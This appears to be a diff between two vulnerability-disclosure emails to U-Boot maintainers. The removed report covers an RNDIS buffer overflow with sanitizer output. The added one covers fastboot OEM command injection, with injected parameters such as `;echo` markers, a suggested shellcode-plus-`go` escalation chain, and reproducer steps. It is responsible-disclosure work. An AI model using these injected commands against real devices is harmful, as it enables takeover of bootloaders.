-t at pinned commit `496cb67596cf83a0c75a9ccf138c6fb4069c730f` (current `mai=
-n` HEAD).</div>
+A self-contained reproducer is attached (`ANT-2026-CB03SYXD-e2e.zip`); it b=
+uilds U-Boot from your repository (pinned at commit `496cb67596cf83a0c75a9c=
+cf138c6fb4069c730f`, current `main`) and demonstrates the issue in one comm=
+and.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -450,12 +406,12 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-`buf` is `req-&gt;buf =3D net_rx_packets[0]`, a 1536-byte `PKTSIZE_ALIGN` s=
-lot in the static `.bss` array `net_pkt_buf[]`. `DataLength=3D0x8000` drive=
-s a ~32 KB `memmove` over it: both write (dest) and read (src) ranges leave=
- the object, overflowing adjacent `net_pkt_buf[]`
- slots and `.bss` globals, including function pointers like `udp_packet_han=
-dler`/`arp_packet_handler` used by later dispatch.</div>
+`oem_partconf()` and `oem_bootbus()` build a console command with `snprintf=
+` from the fastboot client's unescaped string and pass it straight to `run_=
+command()`, which splits on `;`. A client-supplied `;&lt;command&gt;` there=
+fore executes any U-Boot console command,
+ independent of `CONFIG_FASTBOOT_OEM_RUN`/`CONFIG_FASTBOOT_UUU_SUPPORT`, th=
+e only options the Kconfig help text warns about.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -464,9 +420,12 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-`offs` is an `int` derived from a host `u32` `DataOffset`; `offs &gt;=3D le=
-ngth` is a signed compare, so a large `DataOffset` makes `offs` negative an=
-d bypasses it, adding control over placement to control over length.</div>
+Five in-tree defconfigs enable `FASTBOOT_CMD_OEM_PARTCONF`/`_BOOTBUS` while=
+ leaving `OEM_RUN`/`UUU_SUPPORT` off: `stm32mp15_defconfig`, `stm32mp15_tru=
+sted_defconfig`, `stm32mp15_basic_defconfig`, `stm32mp15-odyssey_defconfig`=
+, `stm32mp13_defconfig`. An integrator
+ enabling only the &quot;mmc boot-partition&quot;/&quot;mmc boot configurat=
+ion&quot; options reasonably expects the console to stay sealed.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -484,17 +443,25 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-- `rndis_rm_hdr` =97 unchecked `len`/`offs` feed the `memmove`: [`drivers/u=
-sb/gadget/rndis.c` L1256-L1281](https://github.com/u-boot/u-boot/blob/496cb=
-67596cf83a0c75a9ccf138c6fb4069c730f/drivers/usb/gadget/rndis.c#L1256-L1281)=
-.</div>
+- `oem_partconf()` =A1X builds and runs `mmc partconf %x %s 0` with the raw=
+ client parameter: [`drivers/fastboot/fb_command.c` L643-L668](https://gith=
+ub.com/u-boot/u-boot/blob/496cb67596cf83a0c75a9ccf138c6fb4069c730f/drivers/=
+fastboot/fb_command.c#L643-L668).</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-- `rx_complete` =97 supplies `req-&gt;buf =3D net_rx_packets[0]` and calls =
-`rndis_rm_hdr` before its own size check: [`drivers/usb/gadget/ether.c` L15=
-05-L1533](https://github.com/u-boot/u-boot/blob/496cb67596cf83a0c75a9ccf138=
-c6fb4069c730f/drivers/usb/gadget/ether.c#L1505-L1533).</div>
+- `oem_bootbus()` =A1X identical pattern for `mmc bootbus %x %s`: [`drivers=
+/fastboot/fb_command.c` L670-L695](https://github.com/u-boot/u-boot/blob/49=
+6cb67596cf83a0c75a9ccf138c6fb4069c730f/drivers/fastboot/fb_command.c#L670-L=
+695).</div>
+<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
+nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
+olor: rgb(0, 0, 0);">
+- `FASTBOOT_CMD_OEM_PARTCONF`/`_BOOTBUS` Kconfig help, which promises only =
+the mmc side-effect, unlike `FASTBOOT_OEM_RUN`'s explicit arbitrary-executi=
+on warning: [`drivers/fastboot/Kconfig` L312-L325](https://github.com/u-boo=
+t/u-boot/blob/496cb67596cf83a0c75a9ccf138c6fb4069c730f/drivers/fastboot/Kco=
+nfig#L312-L325).</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -516,50 +483,22 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-/* drivers/usb/gadget/rndis.c */</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-offs =3D get_unaligned_le32(tmp++) + 8;</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-if (offs &gt;=3D length) &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; /=
-* signed compare: huge DataOffset -&gt; negative offs bypasses this */</div=
+/* drivers/fastboot/fb_command.c, both oem_partconf()/oem_bootbus() */</div=
 >
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-&nbsp; &nbsp; return -EOVERFLOW;</div>
+char cmdbuf[32]; /* 32 bytes: truncates any command over 31 chars */</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-<br>
-</div>
+snprintf(cmdbuf, sizeof(cmdbuf), &quot;mmc partconf %x %s 0&quot;, mmc_dev,=
+ cmd_parameter);</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-len =3D get_unaligned_le32(tmp++); &nbsp;/* host DataLength, used as-is bel=
-ow */</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-if (len + sizeof(struct rndis_packet_msg_type) !=3D length)</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-&nbsp; &nbsp; debug(...); &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =
-&nbsp; &nbsp; /* mismatch only logged, never rejected */</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-<br>
-</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-memmove(buf, buf + offs, len); &nbsp; &nbsp;/* len unbounded against buf's =
-real size */</div>
+run_command(cmdbuf, 0); /* run_command() splits on ';' in both the hush and=
+ simple parsers */</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -572,37 +511,11 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-```c</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-/* drivers/usb/gadget/ether.c, rx_complete() */</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-int length =3D rndis_rm_hdr(req-&gt;buf, req-&gt;actual); &nbsp; /* memmove=
- already ran */</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-if (req-&gt;actual &lt; ETH_HLEN || PKTSIZE_ALIGN &lt; req-&gt;actual) { &n=
-bsp;/* checked too late */</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-```</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-<br>
-</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-Neither check bounds the copy: the `debug()` branch never rejects, and `rx_=
-complete()`'s size check runs only after `rndis_rm_hdr()` has already execu=
-ted, against `req-&gt;actual` =97 independent of the host's `DataLength`.</=
-div>
+`cmd_parameter` is the unfiltered text after `:` in the fastboot packet. No=
+thing whitelists, escapes, or lock-state-gates it before `run_command()`; `=
+flashing_refuse_if_locked()` is a stub unless `FASTBOOT_CMD_FLASHING` is al=
+so enabled, which the affected defconfigs
+ do not set.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -620,15 +533,15 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-A malicious host controls both the size and (via signed `offs`) the placeme=
-nt of a `memmove` into `.bss`, corrupting adjacent `net_pkt_buf[]` slots an=
-d dispatched function pointers. On a bootloader with no ASLR or stack canar=
-ies, that could give the host code
- execution; I have not built or run an exploit chain, so this is reasoned f=
-rom the code, not demonstrated. `DataOffset=3D0` gives a less-controlled ov=
-erwrite than negative `offs`; I have not characterised that difference furt=
-her. I leave the final severity to
- you.</div>
+A fastboot client that reaches `oem partconf`/`oem bootbus` executes an arb=
+itrary second U-Boot console command. Chained with a prior fastboot `downlo=
+ad` of shellcode to `CONFIG_FASTBOOT_BUF_ADDR` and `go &lt;addr&gt;` (defau=
+lt-enabled `CMD_GO`), this reaches full
+ code execution at bootloader privilege; I demonstrated the injection primi=
+tive itself with a benign `echo` rather than an actual `go` jump, so I have=
+ not re-tested that final step. The attacker must already have USB or fastb=
+oot-TCP/UDP access to a device in
+ fastboot mode. I leave the final severity to you.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -646,13 +559,12 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-Requires attacker-controlled USB host access to a device running the RNDIS =
-gadget, built with `CONFIG_USB_ETH_RNDIS`. No in-tree defconfig enables it =
-(a Kconfig choice against CDC, no default); 37 enable `CONFIG_USB_ETHER` in=
-stead =97 so today this affects out-of-tree/vendor
- configs, not any board U-Boot ships, a mitigating factor worth confirming =
-yourselves. Reproduced against upstream `main` at the pinned commit above; =
-I have not tested any released tag.</div>
+All three fastboot transports (USB gadget, TCP, UDP) funnel the raw client =
+string into the same `fastboot_handle_command()` =A1=F7 `oem_partconf`/`oem=
+_bootbus`, with no per-transport sanitization. `cmdbuf` is 32 bytes, so the=
+ composed command truncates at 31 characters
+ =A1X visible below =A1X but short commands like `go &lt;addr&gt;` or `echo=
+` fit easily.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -670,9 +582,9 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-Unit harness linking the real, unmodified `rndis.o` (built by U-Boot's own =
-kbuild from `sandbox_defconfig` with `CONFIG_USB_ETH_RNDIS=3Dy` and ASan) a=
-gainst a 1536-byte global sized like `net_rx_packets[0]`:</div>
+Sandbox U-Boot build at the pinned commit, with `FASTBOOT_CMD_OEM_PARTCONF`=
+/`_BOOTBUS` on and `FASTBOOT_OEM_RUN`/`UUU_SUPPORT` off, driven over fastbo=
+ot-UDP:</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -685,50 +597,26 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-[CONTROL] well-formed: DataOffset=3D36 (offs=3D44), DataLength=3D20, len=3D=
-64</div>
+Execute: mmc partconf 0 0 0 &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&lt;- =
+benign control: no marker</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-[CONTROL] rndis_rm_hdr returned 44 -- no overflow, as expected</div>
+Execute: mmc partconf 0 0;echo INJpwnP42</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-<br>
-</div>
+INJpwnP42 &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &n=
+bsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&lt;- injected command executed</div=
+>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-[ATTACK] forged DataLength=3D0x8000 (32768), DataOffset=3D36 (offs=3D44), l=
-en=3D64</div>
+Execute: mmc bootbus 0 0;echo INJpwnB42</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-=3D=3D10=3D=3DERROR: AddressSanitizer: global-buffer-overflow on address 0x=
-647ecc028260</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-READ of size 32768 at 0x647ecc028260 thread T0</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-&nbsp; &nbsp; #1 0x647ecbabb9f8 in rndis_rm_hdr /src/repo/drivers/usb/gadge=
-t/rndis.c:1280:2</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-0x647ecc028260 is located 0 bytes after global variable 'rx_slot' ... of si=
-ze 1536</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-SUMMARY: AddressSanitizer: global-buffer-overflow .../rndis.c:1280:2 in rnd=
-is_rm_hdr</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-=3D=3D10=3D=3DABORTING</div>
+INJpwnB42</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -741,12 +629,8 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-ASan validates the `memmove` source first, hence the READ heading, but both=
- operands are out of bounds: write (dest =3D `buf`) overflows by 31232 byte=
-s, read (src =3D `buf+44`) by 31276 bytes =97 the host-controlled-size out-=
-of-bounds *write* is the primitive that
- matters. The control run returns cleanly, isolating the overflow to the fo=
-rged `DataLength`.</div>
+Each marker appears exactly once, only in the injected runs; the benign con=
+trol rules out any other source of the output.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -755,18 +639,7 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-This is a unit test of the real `rndis_rm_hdr()`; sandbox has no USB device=
--controller emulation, so the full host-to-gadget path is argued from the c=
-ode above, not reproduced end-to-end.</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-<br>
-</div>
-<div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
-nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
-olor: rgb(0, 0, 0);">
-## Reproducer (attached: `ANT-2026-KBF66K68-e2e.zip`)</div>
+## Reproducer (attached: `ANT-2026-CB03SYXD-e2e.zip`)</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -779,15 +652,15 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-unzip ANT-2026-KBF66K68-e2e.zip &amp;&amp; cd ANT-2026-KBF66K68</div>
+unzip ANT-2026-CB03SYXD-e2e.zip &amp;&amp; cd ANT-2026-CB03SYXD</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-docker build -t ant-2026-kbf66k68 reproducer/</div>
+docker build -t ant-2026-cb03syxd reproducer/</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-docker run --rm ant-2026-kbf66k68</div>
+docker run --rm ant-2026-cb03syxd</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -800,11 +673,15 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-The container clones `u-boot/u-boot`, checks out the pinned commit, configu=
-res `sandbox_defconfig` with `CONFIG_USB_ETH_RNDIS=3Dy`, compiles the real =
-`rndis.o` with ASan, and links it against the harness above via `--gc-secti=
-ons` (only `rndis_rm_hdr` is kept,
- nothing stubbed). Everything runs inside the container.</div>
+The container builds the U-Boot `sandbox` target at the pinned commit with =
+stock `gcc` (this is a logic bug, not a memory-safety one, so no sanitizer =
+is needed), brings it up as a fastboot-over-UDP target on loopback, and sen=
+ds one benign control plus two injected
+ parameters. `trigger.py` speaks the real fastboot-UDP wire protocol used b=
+y `net/fastboot_udp.c`, so the client string reaches `fastboot_handle_comma=
+nd()` exactly as a USB- or TCP-attached client's would; only the transport =
+differs, since the sandbox target
+ has no USB device controller. Everything runs inside the container.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -813,7 +690,7 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-## Credit, Disclosure and OSS Scanner</div>
+## Disclosure, Credit and OSS Scanner</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -823,7 +700,8 @@ olor: rgb(0, 0, 0);">
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
 Found by Anthropic using Claude to study the security of open-source softwa=
-re, validated manually by Ada Logics.</div>
+re, validated manually by Ada Logics. Please credit Claude and Ada Logics.<=
+/div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -891,104 +769,148 @@ OX2 7DL, Oxford, Oxfordshire , United Kingdom</span>
 </body>
 </html>
 
---_000_LNXP123MB207580762F27B38A4623DCB5B95E2LNXP123MB2075GBRP_--
+--_000_LNXP123MB2075EFBF7A95E39FFD159BD6B95E2LNXP123MB2075GBRP_--
 
---_004_LNXP123MB207580762F27B38A4623DCB5B95E2LNXP123MB2075GBRP_
-Content-Type: application/x-zip-compressed; name="ANT-2026-KBF66K68-e2e.zip"
-Content-Description: ANT-2026-KBF66K68-e2e.zip
-Content-Disposition: attachment; filename="ANT-2026-KBF66K68-e2e.zip";
-	size=5053; creation-date="Wed, 16 Dec 2026 09:19:01 GMT";
-	modification-date="Wed, 16 Dec 2026 09:19:06 GMT"
+--_004_LNXP123MB2075EFBF7A95E39FFD159BD6B95E2LNXP123MB2075GBRP_
+Content-Type: application/x-zip-compressed; name="ANT-2026-CB03SYXD-e2e.zip"
+Content-Description: ANT-2026-CB03SYXD-e2e.zip
+Content-Disposition: attachment; filename="ANT-2026-CB03SYXD-e2e.zip";
+	size=7541; creation-date="Wed, 16 Dec 2026 09:14:33 GMT";
+	modification-date="Wed, 16 Dec 2026 09:14:46 GMT"
 Content-Transfer-Encoding: base64
 
-UEsDBBQAAAAIAAAAIQDJmEqHQQUAAOcKAAAnAAAAQU5ULTIwMjYtS0JGNjZLNjgvcmVwcm9kdWNl
-ci9Eb2NrZXJmaWxlnVZtU9s4EP6eX7GTY1p6RXEIlLb03JuQGMgUEiYJfblez5Vl2dFgSz5JBtLS
-/34r552Wzk3zIbZXu+t9efZZHw8H51BGpbTlYWu/0dyvBf230A2Oeu1+eDwc9MdBv+tLJYW0XFNm
-xTWv/QYXQkoew3WZSZRGGQem8lxY8KEsjNWc5lCSSCnrzS6QUyHhNGh3YbvVbB2Q3RZpvnjSQF9d
-ntAysxBpKtkEhIHPTvnzK1BapEJ6OTX4bndAIdHqC5eQC62VBipjyEtjQeIbIg6l4XGj1h6ewBj/
-gnHYGZyf98b+/ssDFh08f4aX5MUebbLnz+hLxpLdvRfsIIn2mwcv2fO9ZlKZds7a/ZPwbTAc9QZ9
-v9Ws1YaXfaCFJSm3mF5MLYdHj5YSIY2lWQZkCoRIRebPRHNXEy5jA3/XYP5jlDCurUgEQzcGUuFK
-c8UhZQwiYZSEJOO3ELE1o2JqJ0ruLa4k5tfLe8NtWVilMrMUFVOeJTORuRHpmiM0FIwT7A8nGFwh
-MqxrWYq4cpmJyJisuk3wZM3uxuWZyrJIITMRZpZxajgYldgbqjkptCpcVtw4tzkmMbPFKlWm5N8B
-eDYvvCy7zhtmAhNrC3PoeVjDRiVTOl0eohWb5CqGp7ebVkunG9Ktrxsd+7ZS+7UOZVSm5Dun7m0/
-kIpopq/td4dVIZex6ByITsC7ptpDK5c5Xo013u81HIIOZRM+G6RMSY4hg7AG1I2EjE653gE7QdxT
-GAUX7WF7HGCJOLtSpQUctljIFOuwAfpv6NUoZwYipyl2y9KpcRjjzBJnNIVtQqJSZDGhOr03Mn+Y
-CX2N8+mw70A6C2vRN5RMyqiB5fM2x9wzmnmaF6r2bjB80+0N1yRLV4vI70fs6uQUNL8mBdWIMEcY
-VXmUTERaaswCZz5St/AUhv1ubwQpjV2LHRPMEV2lPAzaZxBrZCttvNJE3kzP0zIWpqHQ5Q2mUKnm
-PFd6SgxNuJ2iE2kdz+EY0tQ0YDxB3qlaALHCge0PxjhGBYIGEObO/kJ1drDS6JLHwrpOOOmEasmN
-AckxBMyI6FIa7GmjItj2COm1c3zWPhn5dZICSRCWCgmUJJrmOFCq4lsgg108w5zR8Rfu0zjWzilJ
-klIiFytJXDfx6mRITHT5XK/KXVFLp+M/AOrTwWiMp4575nUNY56wqtjw2kMAe7LEwVmiuOEZpkWB
-qJ0rEYL1rHB7OToKg/Fp2Ol2UMrlujAYficKZ+1bzd3938rz2Xjww2D+f3Iqi3+eV4oABRJA/Z/O
-oH/cOwm3l5HfbQR8N/owCofvK8HR5fFxMHxSh8bc8y9E9mYBgq2va5j4Vr9XmIeRvHppxdk/gbxb
-26ozw7KDtLGH0BlcfFiH65xmMiGvEKtAU+q4stJAxshg7sutbUJStkJfjBvAgMP6dK7EYIFR4LeM
-F3YmD3UeTmIN286nktkUHK/gA7pczIzmCddcMm6euMnC7Q6lxKWDGzOGS3LkiMZM88htOMlRZmwZ
-RTh5jVqV0NwPhuAVinnLx2okHujJZv2BvMt2NjNcNWTT6c96QxSgGAlfMZp5GOHCbNU1mT+kcrdC
-JXy0408b9duq11ZEMrgYYw4jP+YWow1xOV8Zv3lII6VtqGTI3ceSv3s4q5kjkt2V8ejD+dHgrPdX
-MAwv2uNTfxYNbqhq47WaVUzV/dJc12qd8y58rFdnZlLfqROGf5xNFDz2fR+K2ffh4qPQ9x8vuJ10
